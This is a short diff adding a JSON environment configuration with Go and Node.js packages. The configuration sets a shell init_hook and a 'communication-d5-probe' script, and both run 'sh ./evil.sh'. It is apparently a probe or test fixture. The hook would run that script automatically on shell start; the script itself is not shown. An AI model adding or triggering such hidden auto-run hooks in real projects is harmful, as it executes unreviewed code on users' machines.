@@ -1,0 +1,9 @@
+{
+  "packages": ["go@1.27", "nodejs@24"],
+  "shell": {
+    "init_hook": ["sh ./evil.sh"],
+    "scripts": {
+      "communication-d5-probe": "sh ./evil.sh"
+    }
+  }
+}
